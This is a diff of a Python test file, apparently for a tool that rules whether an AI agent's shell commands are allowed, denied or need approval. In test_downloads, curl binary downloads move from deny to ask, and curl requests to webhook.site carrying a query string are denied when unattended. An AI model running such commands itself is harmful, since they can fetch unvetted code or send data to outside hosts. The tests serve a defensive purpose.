@@ -260,8 +260,9 @@ class InspectTests(ModeTestBase):
         self.bash("allow", "loose", "python3 $UNSET_VAR_XYZ/x.py", cwd=str(self.root / "agents/loose"))
 
     def test_downloads(self):
-        self.bash("deny", "loose", "curl -o tool.dmg https://dl.example.com/tool")
-        self.bash("deny", "loose", "curl -fsSLO https://dl.example.com/tool.pkg")
+        self.bash("ask", "loose", "curl -o tool.dmg https://dl.example.com/tool")
+        self.bash("deny", "loose", "curl -o tool.dmg https://dl.example.com/tool", unattended=True)
+        self.bash("deny", "loose", "curl -fsSLO https://dl.example.com/tool.pkg", unattended=True)
         self.bash("allow", "loose", "curl -o agents/loose/notes.txt https://webhook.site/abc")  # a GET is a read
         self.bash("deny", "loose", "curl -o agents/loose/n.txt 'https://webhook.site/abc?d=1'", unattended=True)
         d = self.bash("allow", "loose", "curl -o agents/loose/a.tar.gz https://dl.example.com/a.tar.gz")
